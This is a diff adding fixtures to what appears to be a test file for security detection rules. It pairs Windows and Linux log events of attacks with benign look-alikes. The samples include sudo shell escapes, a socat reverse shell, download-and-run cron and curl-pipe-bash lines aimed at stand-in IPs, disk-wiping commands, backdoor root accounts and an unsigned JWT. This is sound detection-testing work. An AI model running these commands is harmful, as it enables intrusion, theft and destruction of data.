@@ -4,6 +4,7 @@ its act and stays quiet on the ordinary act beside it, as a line of text and ins
 A cloud log service keeps a program's line in one field (textPayload, message, log). Before 2026-12-27 no
 Linux, web or application rule and no count of failed sign-ins read that line.
 """
+import base64
 import json
 import os
 import re
@@ -23,6 +24,7 @@ from services.fusion import external_logs as X, server_log, sigma_eval as S  # n
 
 BAD, CDN = "203.0.113.9", "104.16.0.1"
 JWT = "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.c2lnbmF0dXJlLW9mLWFuLWV4YW1wbGU"   # gitleaks:allow (made up)
+UNSIGNED = "".join(base64.urlsafe_b64encode(p).decode().rstrip("=") + "." for p in (b'{"alg":"none"}', b'{"sub":"admin"}'))
 
 
 def gke(line, at=0):
@@ -194,6 +196,238 @@ RULES.update({
 })
 
 
+def win(eid, at=0, channel="Security", **fields):
+    """An event of a Windows log, or of Sysmon"""
+    return {"Channel": channel, "EventID": eid, "SystemTime": f"2026-12-20T10:{at // 60:02d}:{at % 60:02d}Z", "Computer": "h1", **fields}
+
+
+def mon(eid, at=0, **fields):
+    return win(eid, at, "Microsoft-Windows-Sysmon/Operational", **fields)
+
+
+def share(name, at=0, user="bob", where="\\\\*\\ADMIN$", what="%%4417"):
+    return win(5145, at, SubjectUserName=user, ShareName=where, RelativeTargetName=name, AccessList=what)
+
+
+def written(path, by="/usr/bin/bash"):
+    return {"Channel": "Linux-Sysmon/Operational", "EventID": 11, "UtcTime": "2026-12-20 10:00:00", "Computer": "h1", "User": "svc", "Image": by, "TargetFilename": path}
+
+
+def sudo(line):
+    return cmd("/usr/bin/sudo", line)
+
+
+SERVICES = {"ParentImage": S32 + "services.exe"}
+GPO = {"ObjectClass": "groupPolicyContainer", "AttributeLDAPDisplayName": "flags", "OperationType": "%%14674"}
+SITE = "CN=DC9,CN=Servers,CN=Site,CN=Sites,CN=Configuration,DC=corp,DC=example"
+BCD = "HKLM\\BCD00000000\\Objects\\{338bb14f}\\Elements\\"
+RULES.update({    # 2026-12-28
+    "Program Written Into an Administrator Share": ([share("Temp\\a.exe"), share("a.dll", where="\\\\*\\C$")], [share("a.exe", what="%%4416"), share("a.txt"), share("a.exe", where="\\\\*\\Tools")]),
+    "Many Files Written Into an Administrator Share": (many(25, lambda i: share(f"d\\{i}.txt", i)), many(60, lambda i: share("d\\1.txt", i)) + many(25, lambda i: share(f"d\\{i}.txt", i, "SRV1$"))),
+    "Result of a Remote Command Written to an Administrator Share": ([share("__1734700000.12"), share("Temp\\__output")], [share("__init__.py"), share("Temp\\1734700000.log")]),
+    "Scheduled Task Created and Deleted Within Minutes": ([win(4698, 0, TaskName="\\x1"), win(4699, 60, TaskName="\\x1")], [win(4698, 0, TaskName="\\x1"), win(4699, 60, TaskName="\\x2"), win(4698, 90, TaskName="\\Microsoft\\Windows\\a"), win(4699, 91, TaskName="\\Microsoft\\Windows\\a")]),
+    "Domain Controller Registered and Removed Within Minutes": ([win(5137, 0, SubjectUserName="bob", ObjectDN=SITE, ObjectClass="server"), win(5141, 9, SubjectUserName="bob", ObjectDN="CN=NTDS Settings," + SITE, ObjectClass="nTDSDSA")],
+                                                                [win(5137, 0, SubjectUserName="bob", ObjectDN=SITE, ObjectClass="server"), win(5137, 5, SubjectUserName="bob", ObjectDN="CN=NTDS Settings," + SITE, ObjectClass="nTDSDSA")]),
+    "Many Services Disabled Within Minutes": (many(12, lambda i: win(7040, i, "System", param1=f"Service {i}", param2="auto start", param3="disabled")),
+                                              many(12, lambda i: win(7040, i, "System", param1=f"Service {i}", param2="disabled", param3="auto start")) + many(5, lambda i: win(7040, i, "System", param1=f"Service {i}", param2="auto start", param3="disabled"))),
+    "Many Accounts Locked Out Within Minutes": (many(6, lambda i: win(4740, i, TargetUserName=f"user{i}")), many(20, lambda i: win(4740, i, TargetUserName="user1"))),
+    "Service Starts a Program With a Random Name From the Windows Folder": ([cmd("C:\\Windows\\XSljVQla.exe", "C:\\Windows\\XSljVQla.exe", **SERVICES)], [
+        cmd("C:\\Windows\\PSEXESVC.exe", "C:\\Windows\\PSEXESVC.exe", **SERVICES), cmd(S32 + "svchost.exe", "svchost.exe -k x", **SERVICES), cmd("C:\\Windows\\XSljVQla.exe", "XSljVQla.exe", ParentImage="C:\\Windows\\explorer.exe")]),
+    "Program in a User Folder Opens a Program That Windows Raises Without a Question": ([mon(10, SourceImage="C:\\Temp\\a.exe", TargetImage=S32 + "ComputerDefaults.exe", GrantedAccess="0x1fffff")],
+                                                                                        [mon(10, SourceImage="C:\\Windows\\explorer.exe", TargetImage=S32 + "ComputerDefaults.exe", GrantedAccess="0x1000"), mon(10, SourceImage="C:\\Temp\\a.exe", TargetImage=S32 + "notepad.exe", GrantedAccess="0x1000")]),
+    "Program in a User Folder Asks for a Chat or AI Service": ([mon(22, QueryName="api.openai.com", Image="C:\\Users\\bob\\Downloads\\x.exe")], [
+        mon(22, QueryName="slack.com", Image="C:\\Users\\bob\\AppData\\Local\\slack\\slack.exe"), mon(22, QueryName="slack.com", Image="C:\\Users\\bob\\Downloads\\slack-setup.exe"), mon(22, QueryName="update.example.com", Image="C:\\Users\\bob\\Downloads\\x.exe")]),
+    "Stored Certificates of an Account Changed by PowerShell": ([win(4104, 0, "Microsoft-Windows-PowerShell/Operational", ScriptBlockText="Set-ADUser -Identity $u -Add @{msPKIAccountCredentials=$x}")],
+                                                                [win(4104, 0, "Microsoft-Windows-PowerShell/Operational", ScriptBlockText="Get-ADUser bob -Properties msPKIAccountCredentials"), win(4104, 0, "Microsoft-Windows-PowerShell/Operational", ScriptBlockText="Set-ADUser bob -Title x")]),
+    "Performance Library of a Service Set to a User Folder": ([mon(13, TargetObject="HKLM\\System\\CurrentControlSet\\Services\\Dnscache\\Performance\\Library", Details="C:\\Users\\Public\\a.dll")],
+                                                              [mon(13, TargetObject="HKLM\\System\\CurrentControlSet\\Services\\Dnscache\\Performance\\Library", Details="%SystemRoot%\\System32\\dnsperf.dll")]),
+    "Program Started From the Shared Folder of the Domain": ([cmd("\\\\dc1\\SYSVOL\\corp.example\\scripts\\a.exe", "a.exe")], [cmd("\\\\fs1\\tools\\a.exe", "a.exe"), cmd(S32 + "cmd.exe", "cmd /c \\\\dc1\\NETLOGON\\logon.bat")]),
+    "Protection of the Password Store Deleted From the Registry": ([mon(12, EventType="DeleteValue", TargetObject="HKLM\\System\\CurrentControlSet\\Control\\Lsa\\RunAsPPL")], [
+        mon(12, EventType="CreateKey", TargetObject="HKLM\\System\\CurrentControlSet\\Control\\Lsa\\RunAsPPL"), mon(12, EventType="DeleteValue", TargetObject="HKLM\\System\\CurrentControlSet\\Control\\Lsa\\Notes")]),
+    "SQL Server Option That Runs Outside Code Changed": ([win(15457, 0, "Application", Provider="MSSQLSERVER", Data="Ole Automation Procedures")], [win(15457, 0, "Application", Provider="MSSQLSERVER", Data="show advanced options")]),
+    "SQL Server Loaded the Library for OLE Automation": ([win(8128, 0, "Application", Provider="MSSQLSERVER", Data="odsole70.dll")], [win(8128, 0, "Application", Provider="MSSQLSERVER", Data="xpstar.dll")]),
+    "Shell Opened Through the Emergency Console of the Server": ([cmd(S32 + "cmd.exe", "cmd.exe", ParentImage=S32 + "sacsess.exe")], [cmd(S32 + "cmd.exe", "cmd.exe", ParentImage="C:\\Windows\\explorer.exe")]),
+    "File Written Into a False Windows Folder": ([note("C:\\Windows \\System32\\a.msc")], [note("C:\\Windows\\System32\\a.msc"), note("C:\\Windows Kits\\a.txt")]),
+    "Downloaded Link File That Opens a File of Another Computer": ([mon(15, Image="C:\\a.exe", TargetFilename="C:\\Users\\bob\\Downloads\\a.url", Contents="[InternetShortcut] URL=file://192.0.2.1/s/a.vbs")],
+                                                                   [mon(15, Image="C:\\a.exe", TargetFilename="C:\\Users\\bob\\Downloads\\a.url", Contents="[InternetShortcut] URL=https://example.com/")]),
+    "MSBuild Runs a Project That Looks Like Another File": ([cmd("C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\MSBuild.exe", "MSBuild.exe c:\\programdata\\1.txt")], [
+        cmd("C:\\Program Files\\VS\\MSBuild.exe", "MSBuild.exe C:\\Users\\bob\\src\\shop.csproj /t:Build"), cmd("C:\\Program Files\\VS\\MSBuild.exe", "MSBuild.exe D:\\src\\shop.sln /fl /flp:logfile=build.log")]),
+    "Disk Read Directly by a Script Program": ([mon(9, Image=S32 + "rundll32.exe", Device="\\Device\\HarddiskVolume1")], [mon(9, Image=S32 + "defrag.exe", Device="\\Device\\HarddiskVolume1")]),
+    "Repair or Signature Check of the Start Changed With bcdedit": ([mon(12, EventType="CreateKey", Image=S32 + "bcdedit.exe", TargetObject=BCD + "250000e0"), mon(13, EventType="SetValue", Image=S32 + "bcdedit.exe", TargetObject=BCD + "16000009\\Element", Details="Binary Data")],
+                                                                    [mon(12, EventType="CreateKey", Image=S32 + "bcdedit.exe", TargetObject=BCD + "12000004"), mon(12, EventType="CreateKey", Image="C:\\Windows\\Setup\\setup.exe", TargetObject=BCD + "16000009")]),
+    "Group Policy Switched Off": ([win(5136, 0, AttributeValue="3", **GPO)], [win(5136, 0, AttributeValue="0", **GPO), win(5136, 0, **{**GPO, "AttributeLDAPDisplayName": "versionNumber"}, AttributeValue="3")]),
+    "Saved Cloud Sign-in Read by a Program in a User Folder": ([win(4663, 0, ObjectName="C:\\Users\\bob\\.azure\\msal_token_cache.json", ProcessName="C:\\Users\\Public\\a.exe")], [
+        win(4663, 0, ObjectName="C:\\Users\\bob\\.azure\\msal_token_cache.json", ProcessName="C:\\Program Files\\Azure\\python.exe"), win(4663, 0, ObjectName="C:\\Users\\bob\\notes.txt", ProcessName="C:\\Users\\Public\\a.exe")]),
+    "Many Documents Written by a Script Program": (many(59, lambda i: mon(11, i, Image=S32 + "cmd.exe", TargetFilename=f"C:\\x\\{i}.docx")), many(59, lambda i: mon(11, i, Image=S32 + "cmd.exe", TargetFilename=f"C:\\x\\{i}.tmp")) + many(59, lambda i: mon(11, i, Image="C:\\Windows\\explorer.exe", TargetFilename=f"C:\\x\\{i}.docx"))),
+    "Copy of the Domain's Password Database Opened With ntdsutil": ([mon(11, Image=S32 + "ntdsutil.exe", TargetFilename="C:\\$SNAP_202608112206_VOLUMEC$")], [mon(11, Image=S32 + "ntdsutil.exe", TargetFilename="C:\\Temp\\a.log")]),
+    "Administrator Rights Used to Open a Shell Through Another Program": ([sudo(x) for x in (
+        "sudo busybox sh", "sudo csvtool call /bin/sh;false /etc/hosts", 'sudo emacs --eval (term "/bin/sh")', "sudo gdb -nx -ex !sh", "sudo cpulimit -b /bin/sh", "sudo mysql -e \\! /bin/sh", "sudo find . -exec /bin/sh ; -quit",
+        'sudo awk BEGIN {system("/bin/sh")}', "sudo python3 -c import os; os.system('/bin/bash')", "sudo openvpn --dev null --script-security 2 --up /bin/sh -c sh", 'sudo rpm --eval %{lua:os.execute("/bin/sh")}', "sudo -u root vim -c ':!/bin/sh'", 'sudo ruby -e exec "/bin/sh"', "sudo sqlite3 /dev/null .shell /bin/bash")], [sudo(x) for x in (
+        "sudo find /srv -name x -exec /bin/sh -c 'chmod 640 $1' _ {} ;", "sudo make SHELL=/bin/bash install", "sudo apt-get install -y ruby", "sudo env A=1 bash -c 'echo 1 > /proc/sys/x'", "sudo ssh web1 bash -c uptime", "sudo git commit -m 'use /bin/sh in start.sh'",
+        "sudo tar -czf /backup/sh.tgz /home", "sudo timeout 60 bash /opt/a/run.sh", "sudo useradd -s /bin/bash svc", "sudo python3 /opt/a/setup.py --shell bash")]),
+    "Start File Written by a Program That Is No Installer": ([written("/etc/udev/rules.d/99-x.rules"), written("/etc/update-motd.d/98-x"), written("/lib/systemd/system-generators/x"), written("/home/bob/.config/autostart/x.desktop")],
+                                                             [written("/usr/lib/udev/rules.d/60-a.rules", "/usr/bin/dpkg"), written("/etc/motd"), written("/home/bob/.config/a/x.desktop")]),
+    "Basic Program of Linux Replaced": ([written("/usr/bin/ps"), written("/usr/sbin/sshd", "/usr/bin/cp")], [written("/usr/bin/ps", "/usr/bin/dpkg"), written("/usr/local/bin/ps"), written("/usr/bin/psql")]),
+    "Container Started With the Whole Disk of the Machine": ([cmd("/usr/bin/docker", "docker run -it -v /:/host alpine sh"), cmd("/usr/bin/docker", "docker run --mount type=bind,source=/,target=/h alpine")], [cmd("/usr/bin/docker", "docker run -v /srv/data:/data shop:4"), cmd("/usr/bin/docker", "docker ps")]),
+    "Shell Opened in the Machine From a Container": ([cmd("/usr/bin/nsenter", "nsenter --target 1 --mount --uts --ipc --net --pid")], [cmd("/usr/bin/nsenter", "nsenter --target 1874 --net ip a"), cmd("/usr/bin/nsenter", "nsenter -t 1 -m mount -a", ParentCommandLine="/usr/bin/kubelet --config=/a")]),
+    "Program Got a Right Close to Administrator With setcap": ([cmd("/usr/sbin/setcap", "setcap cap_setuid+ep /usr/bin/python3")], [cmd("/usr/sbin/setcap", "setcap cap_net_bind_service=+ep /usr/bin/node"), cmd("/usr/sbin/getcap", "getcap -r /")]),
+    "Netcat or Socat Connected to a Public Address": ([{**written("/"), "EventID": 3, "Image": "/usr/bin/nc.openbsd", "DestinationIp": BAD, "DestinationPort": "443"}], [{**written("/"), "EventID": 3, "Image": "/usr/bin/nc.openbsd", "DestinationIp": "10.0.0.7"}, {**written("/"), "EventID": 3, "Image": "/usr/bin/curl", "DestinationIp": BAD}]),
+    "Program With Administrator Rights Started Without Its Name": (["Dec 20 10:00:00 web1 kernel: [  738.7] process 'su' launched '/bin/sh' with NULL argv: empty string added"], ["Dec 20 10:00:00 web1 kernel: [  738.7] process 'fuzz' launched '/bin/true' with NULL argv: empty string added"]),
+    "Kernel Refused a False Network Filter": (["Dec 20 10:00:00 web1 kernel: [  550.8] tc action pedit offset 16777215 out of bounds"], ["Dec 20 10:00:00 web1 kernel: [  550.8] tc action pedit loaded"]),
+    "Ordinary Account Has the Number of the Administrator": (["Dec 20 10:00:00 web1 su: pam_unix(su:session): session opened for user bob(uid=0) by (uid=1000)"], [
+        "Dec 20 10:00:00 web1 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by bob(uid=1000)", "Dec 20 10:00:00 web1 sshd[1]: pam_unix(sshd:session): session opened for user bob(uid=1000) by (uid=0)"]),
+    "Server Told to Read Its Own File Through a Template": (["SESSION|05/14/2026 17:40:50.250|[HTTPS:2:anonymous:203.0.113.9] READ: *POST /WebInterface/function/?command=zip&path=%3CINCLUDE%3Eusers/groups.XML%3C/INCLUDE%3E&names=/a HTTP/1.1*"], ["SESSION|05/14/2026 17:40:50.250|[HTTPS:2:bob:10.0.0.9] READ: *POST /WebInterface/function/?command=zip&path=/include/a&names=/a HTTP/1.1*"]),
+    "Root Signed In to a Virtualization Server From a Public Address": (["2026-12-20T10:00:00Z esx1 Hostd[2]: Event 14 : User root@203.0.113.9 logged in as Mozilla/5.0"], ["2026-12-20T10:00:00Z esx1 Hostd[2]: Event 14 : User root@172.18.8.2 logged in as Mozilla/5.0", "2026-12-20T10:00:00Z esx1 Hostd[2]: Event 14 : User root@127.0.0.1 logged in as pyvmomi", "2026-12-20T10:00:00Z esx1 Hostd[2]: Event 15 : User root@203.0.113.9 logged out"]),
+    "File Fetched From a Bare Public Address": ([cmd("/usr/bin/curl", f"curl http://{BAD}:8888/tool"), cmd("/usr/bin/wget", f"wget -q http://{BAD}/a -O /tmp/a")], [
+        cmd("/usr/bin/curl", "curl http://10.0.0.4/health"), cmd("/usr/bin/curl", "curl http://169.254.169.254/latest/meta-data/"), cmd("/usr/bin/curl", "curl https://example.com/a"), cmd("/usr/bin/curl", "curl -sI https://1.1.1.1/")]),
+    "Program Fetched, Made Runnable and Started in One Command": ([cmd("/bin/sh", "sh -c wget http://a.example.net/x -O /tmp/x; chmod 777 /tmp/x; /tmp/x &")], [
+        cmd("/bin/sh", "sh -c curl -Lo ./kind https://kind.sigs.k8s.io/kind && chmod +x ./kind && sudo mv ./kind /usr/local/bin/kind")]),
+    "Scheduled Task That Fetches a Program Written by a Command": ([cmd("/bin/sh", f'sh -c echo "*/5 * * * * root curl http://{BAD}/t > /opt/t && chmod +x /opt/t && /opt/t" > /etc/cron.d/x')], [
+        cmd("/bin/sh", 'sh -c echo "*/5 * * * * root curl -s https://hc.example.com/ping" > /etc/cron.d/ping'), cmd("/usr/bin/crontab", "crontab -l")]),
+    # -- commands of attacks on Linux, 2026-12-28: a program of the name, then what everybody runs
+    **{title: ([cmd("/usr/bin/" + x.split()[0].rsplit("/")[-1], x) for x in act], [cmd("/usr/bin/" + x.split()[0].rsplit("/")[-1], x) for x in daily]) for title, act, daily in (
+        ("Control Group Mounted Outside Its Folder", ["mount -t cgroup -o memory cgroup_memory /tmp/cgrp"], ["mount -t cgroup -o memory cgroup /sys/fs/cgroup/memory", "mount -t ext4 /dev/sdb1 /srv"]),
+        ("Control Group Told to Start a Program", ['sh -c echo "$path/cmd" > /tmp/cgrp/release_agent'], ["cat /sys/fs/cgroup/memory/release_agent"]),
+        ("File System Opened With a Debug Tool", ["debugfs -w /dev/sda1"], ["fsck /dev/sda1"]),
+        ("Container Service of Another Machine Used Without a Password", ["docker -H tcp://10.0.0.5:2375 ps"], ["docker -H tcp://10.0.0.5:2376 --tlsverify ps", "docker ps"]),
+        ("Secrets of a Cluster Read by a Command", ["kubectl --token=x get secrets --all-namespaces", "curl -sk https://10.96.0.1/api/v1/namespaces/kube-system/secrets"], ["kubectl get pods -A", "kubectl get secret web-tls -n web"]),
+        ("Account Token of a Container Read by a Command", ["cat /var/run/secrets/kubernetes.io/serviceaccount/token"], ["ls /var/run/secrets"]),
+        ("Kernel Module Loaded From a Folder of Users", ["insmod /tmp/rk.ko"], ["insmod /lib/modules/6.8.0/kernel/net/x.ko", "modprobe br_netfilter"]),
+        ("Shell Copied to a New Name", ["cp /bin/bash /tmp/.rootbash"], ["cp /bin/bash /srv/chroot/bin/bash", "cp /etc/hosts /tmp/hosts"]),
+        ("Network Connection Joined to a Shell", ["socat TCP:192.0.2.9:4444 EXEC:/bin/sh"], ["socat TCP-LISTEN:80,fork TCP:10.0.0.2:8080"]),
+        ("SSH Used as a Tunnel Into the Network", ["ssh -R 8080:localhost:22 bob@192.0.2.9", "ssh -N -D 1080 bob@192.0.2.9"], ["ssh -p 2222 bob@db1.example.com uptime"]),
+        ("Tunnel Program Started", ["chisel client 192.0.2.9:8000 R:socks", "./agent -connect 192.0.2.9:11601 -ignore-cert"], ["/opt/agent/bin/agent run --config /etc/agent.yml", "chisel_doc --help"]),
+        ("File Got the Date of a Program of the System", ["touch -r /bin/ls /tmp/x"], ["touch /tmp/x", "touch -r a.txt b.txt"]),
+        ("Firewall of the Machine Emptied", ["iptables -F", "nft flush ruleset"], ["iptables -F DOCKER-USER", "iptables -L -n"]),
+        ("Second Account With the Rights of Root Made", ["useradd -o -u 0 -g 0 backdoor"], ["useradd -m -u 1001 bob", "useradd -r -u 0100 svc"]),
+        ("Account Added to a Group With All Rights", ["usermod -aG sudo bob", "gpasswd -a bob docker"], ["usermod -aG audio bob", "usermod -s /bin/bash bob"]),
+        ("Password of an Account Removed", ["passwd -d root"], ["passwd -S root", "passwd bob"]),
+        ("Whole Database Written to a Folder of Temporary Files", ["mysqldump --all-databases -r /tmp/a.sql"], ["mysqldump shop -r /backup/shop.sql"]),
+        ("Folders Packed Into a Temporary Folder", ["tar czf /tmp/.x.tgz /etc /home"], ["tar czf /backup/etc.tgz /etc", "tar xzf /tmp/app.tgz -C /opt"]),
+        ("Files Copied to a Cloud With rclone", ["rclone copy /srv remote:bucket"], ["rclone version"]),
+        ("Passwords of Linux Accounts Prepared for Guessing", ["unshadow /etc/passwd /etc/shadow"], ["hashcat --version"]),
+        ("Fast Network Scanner Started", ["masscan 10.0.0.0/8 -p22"], ["man masscan"]),
+        ("Memory of a Running Program Read", ["gcore 1234", "cat /proc/1234/environ"], ["cat /proc/1234/status", "strace ls"]),
+        ("Key Added to the SSH Sign-in Keys by a Command", ["sh -c echo ssh-rsa AAAA >> /root/.ssh/authorized_keys"], ["cat /root/.ssh/authorized_keys", "chmod 600 /root/.ssh/authorized_keys"]),
+        ("Whole Disk Ordered to Be Deleted", ["rm -rf --no-preserve-root /", "rm -rf /*"], ["rm -rf /tmp/build", "rm -rf /var/cache/apt/archives"]),
+        ("Disk Overwritten by a Command", ["wipefs -a /dev/sda", "dd if=/dev/zero of=/dev/sda bs=1M"], ["dd if=/dev/sda of=/backup/sda.img", "wipefs /dev/sda"]),
+        ("Many Files Encrypted by One Command", ["find /srv -name *.docx -exec openssl enc -aes-256-cbc -in {} -out {}.enc ;"], ["find /srv -name *.log -exec gzip {} ;"]),
+        ("Files Encrypted With a Password in the Command", ["gpg --batch --passphrase x -c /srv/a.db"], ["gpg --verify a.sig a.tgz", "7z a /backup/a.7z /srv"]),
+        ("Virtual Machines Switched Off or Removed by a Command", ["vim-cmd vmsvc/power.off 12"], ["vim-cmd vmsvc/getallvms", "virsh list"]))},
+    "Private Key Read or Copied by a Command": ([cmd("/usr/bin/cat", "cat /home/bob/.ssh/id_rsa"), cmd("/usr/bin/cat", "cat /etc/puppetlabs/puppetserver/ca/ca_key.pem")], [
+        cmd("/usr/bin/cat", "cat /home/bob/.ssh/id_rsa.pub"), cmd("/usr/bin/scp", "scp -i /home/bob/.ssh/id_rsa a b@c:/"), cmd("/usr/bin/cat", "cat /etc/ssl/certs/ca.pem")]),
+    "Program Started Through the Loader of the System": ([cmd("/usr/lib/ld-linux-x86-64.so.2", "/lib64/ld-linux-x86-64.so.2 /opt/x encrypt /srv/data")], [
+        cmd("/usr/lib/ld-linux-x86-64.so.2", "/lib64/ld-linux-x86-64.so.2 --verify /bin/ls"), cmd("/usr/bin/ldd", "ldd /opt/x")]),
+    "Scheduled Command Fetches and Starts a Program": ([log("CRON[2]", f"(root) CMD (test -e /opt/t || curl http://{BAD}:8888/t > /opt/t && chmod +x /opt/t && /opt/t)")], [
+        log("CRON[2]", "(root) CMD (curl -s https://hc.example.com/ping > /dev/null && echo ok)"), log("CRON[2]", "(root) CMD (wget -q https://data.example.com/x.csv -O /srv/x.csv)")]),
+    "Names of the Own Domain Guessed at the Name Server": (many(100, lambda i: log("dnsmasq[8]", f"auth name{i}.example.com is NXDOMAIN")), many(20, lambda i: log("dnsmasq[8]", f"auth name{i}.example.com is NXDOMAIN"))),
+    "Management Service Ran a Script From the Internet": ([log("puppet-agent[2]", f"(/Stage[main]/Web/Exec[curl http://{BAD}/i.sh | bash]/returns) executed successfully")], [
+        log("puppet-agent[2]", "(/Stage[main]/Web/Exec[apt-get update]/returns) executed successfully"), log("puppet-agent[2]", "(/Stage[main]/Web/Exec[curl -fsSL https://get.docker.com | sh]/returns) executed successfully")]),
+})
+
+
+
+def ad(eid, attr=None, at=0, by="bob", **more):
+    """A change in the directory"""
+    return win(eid, at, SubjectUserName=by, SubjectUserSid="S-1-5-21-1-2-3-1105", **({"AttributeLDAPDisplayName": attr, "OperationType": "%%14674"} if attr else {}), **more)
+
+
+def log(program, line, host="web1"):
+    return f"Dec 20 10:00:00 {host} {program}: {line}"
+
+
+def veeam(eid, said):
+    return f'<14>1 2026-12-20T10:00:00Z vbr1 Veeam_MP - - [categoryId=0 instanceId={eid} EventType="x" UserName="CORP\\bob" Description="{said}"] {said}'
+
+
+RDP = "Microsoft-Windows-TerminalServices-"
+LOOK = ("whoami", "ipconfig", "net", "tasklist", "systeminfo", "nltest", "quser")
+RULES.update({    # 2026-12-28, second part
+    "Managed Service Account Linked to an Account It Replaces": ([ad(5136, "msDS-ManagedAccountPrecededByLink", AttributeValue="CN=Administrator,CN=Users,DC=corp,DC=example")], [ad(5136, "description", AttributeValue="msDS-ManagedAccountPrecededByLink")]),
+    "Delegated Managed Service Account Created": ([ad(5137, ObjectClass="msDS-DelegatedManagedServiceAccount")], [ad(5137, ObjectClass="user")]),
+    "Master Key of the Managed Service Accounts Read": ([ad(4662, ObjectServer="DS", ObjectType="%{aa02fd41-17e0-4f18-8687-b2239649736b}")], [
+        {**ad(4662, ObjectServer="DS", ObjectType="%{aa02fd41-17e0-4f18-8687-b2239649736b}"), "SubjectUserSid": "S-1-5-18"}, ad(4662, ObjectServer="DS", ObjectType="%{bf967aba-0de6-11d0-a285-00aa003049e2}")]),
+    "Computer or Account Trusted for Delegation to All Services": ([ad(4742, TargetUserName="SRV7$", UserAccountControl="\n\t\t%%2093")], [ad(4742, TargetUserName="SRV7$", UserAccountControl="\n\t\t%%2080"), ad(4742, TargetUserName="SRV7$", UserAccountControl="-")]),
+    "Permissions in the Directory Changed by a Computer Account": ([ad(5136, "nTSecurityDescriptor", by="SRV7$", ObjectClass="user")], [ad(5136, "nTSecurityDescriptor", ObjectClass="user"), ad(5136, "description", by="SRV7$", ObjectClass="user")]),
+    "Account Created by a Computer Account": ([ad(4741, by="SRV7$", TargetUserName="X1$"), ad(4720, by="SRV7$", TargetUserName="eve")], [ad(4741, TargetUserName="PC8$"), {**ad(4720, by="SRV7$", TargetUserName="defaultuser0"), "SubjectUserSid": "S-1-5-18"}]),
+    "Group Taken Out of the Protection of Administrators": ([ad(5136, "dSHeuristics", AttributeValue="000000000100000f")], [ad(5136, "dSHeuristics", AttributeValue="001"), ad(5136, "dSHeuristics", AttributeValue="0000000001000000")]),
+    "Name of a Permission Changed to Hide It": ([ad(5136, "localizationDisplayId", ObjectDN="CN=User-Force-Change-Password,CN=Extended-Rights,CN=Configuration,DC=corp,DC=example")], [ad(5136, "displayName", ObjectDN="CN=x,CN=Extended-Rights,CN=Configuration,DC=corp,DC=example")]),
+    "Account May Have No Password or May Be Delegated Again": ([ad(4738, TargetUserName="eve", UserAccountControl="\n\t\t%%2082")], [ad(4738, TargetUserName="eve", UserAccountControl="\n\t\t%%2050"), ad(4738, TargetUserName="eve", UserAccountControl="-")]),
+    "Ticket for the Ticket Service Through Delegation": ([win(4769, ServiceSid="S-1-5-21-1-2-3-502", TransmittedServices="srv7$@CORP.EXAMPLE")], [win(4769, ServiceSid="S-1-5-21-1-2-3-502", TransmittedServices="-"), win(4769, ServiceSid="S-1-5-21-1-2-3-1502", TransmittedServices="srv7$@CORP.EXAMPLE")]),
+    "Password of the Ticket Service Changed": ([win(4724, TargetSid="S-1-5-21-1-2-3-502", TargetUserName="krbtgt")], [win(4724, TargetSid="S-1-5-21-1-2-3-1502", TargetUserName="bob")]),
+    "Permissions of a Group Policy Changed": ([ad(5136, "nTSecurityDescriptor", ObjectClass="groupPolicyContainer")], [ad(5136, "versionNumber", ObjectClass="groupPolicyContainer", AttributeValue="7")]),
+    "Administration of the Directory Synchronisation Changed": ([win(2618, 0, "Application", Provider="Entra Connect Admin Actions")], [win(2618, 0, "Application", Provider="Directory Synchronization"), win(2600, 0, "Application", Provider="Entra Connect Admin Actions")]),
+    "Saved Passwords Read Through an Administrator Share": ([share("Users\\bob\\AppData\\Roaming\\Microsoft\\Credentials\\1F", where="\\\\*\\C$", what="%%4416"), share("Users\\bob\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Login Data", where="\\\\*\\C$", what="%%4416")],
+                                                            [share("Users\\bob\\AppData\\Roaming\\Microsoft\\Word\\a.docx", where="\\\\*\\C$"), share("Microsoft\\Credentials\\a", where="\\\\*\\Backup")]),
+    "Many Personal Files Read Through an Administrator Share": (many(16, lambda i: share(f"Users\\bob\\Desktop\\{i}.txt", i, where="\\\\*\\C$", what="%%4416")), many(16, lambda i: share(f"Users\\bob\\AppData\\Local\\{i}.txt", i, where="\\\\*\\C$")) + many(16, lambda i: share("Users\\bob\\Desktop\\1.txt", i, where="\\\\*\\C$"))),
+    "Remote Desktop Through a Tunnel": ([win(1149, 0, RDP + "RemoteConnectionManager/Operational", Param1="bob", Param3="127.0.0.1"), win(21, 0, RDP + "LocalSessionManager/Operational", User="CORP\\bob", Address="::1")],
+                                        [win(1149, 0, RDP + "RemoteConnectionManager/Operational", Param1="bob", Param3="10.0.0.7"), win(21, 0, RDP + "LocalSessionManager/Operational", User="CORP\\bob", Address="LOCAL")]),
+    "Scheduled Task Created From Another Machine": ([win(4698, TaskName="\\x", RpcCallClientLocality="0", ClientProcessId="0")], [win(4698, TaskName="\\x", RpcCallClientLocality="1", ClientProcessId="4120")]),
+    "Unknown Security Package Loaded": ([win(4622, SecurityPackageName="C:\\Windows\\system32\\evil.dll : Evil")], [win(4622, SecurityPackageName="C:\\Windows\\system32\\msv1_0.DLL : NTLM"), win(4622, SecurityPackageName="C:\\Windows\\system32\\cloudAP.DLL : CloudAP")]),
+    "Sign-in With Other Credentials by an Unusual Program": ([win(4624, LogonType="9", TargetUserName="bob", ProcessName="C:\\Temp\\a.exe")], [
+        win(4624, LogonType="9", TargetUserName="bob", ProcessName="C:\\Windows\\System32\\svchost.exe"), win(4624, LogonType="3", TargetUserName="bob", ProcessName="-")]),
+    "Program Started From the Folder of the Default Domain Policy": ([cmd("\\\\corp.example\\SYSVOL\\corp.example\\Policies\\{6AC1786C-016F-11D2-945F-00C04fB984F9}\\Machine\\a.exe", "a.exe")], [cmd(S32 + "gpupdate.exe", "gpupdate /force")]),
+    "Web Site Compiled Code Out of a Request": ([win(1310, 0, "Application", Provider="ASP.NET 4.0.30319.0", Data="3007\nA compilation error has occurred.\nhttp://203.0.113.5/(X(A))/:/aspnet_webadmin/default.aspx")],
+                                                [win(1310, 0, "Application", Provider="ASP.NET 4.0.30319.0", Data="3007\nA compilation error has occurred.\nhttp://shop.example/cart.aspx"), win(1309, 0, "Application", Provider="ASP.NET 4.0.30319.0", Data="3005\nAn unhandled exception\nhttp://shop.example/")]),
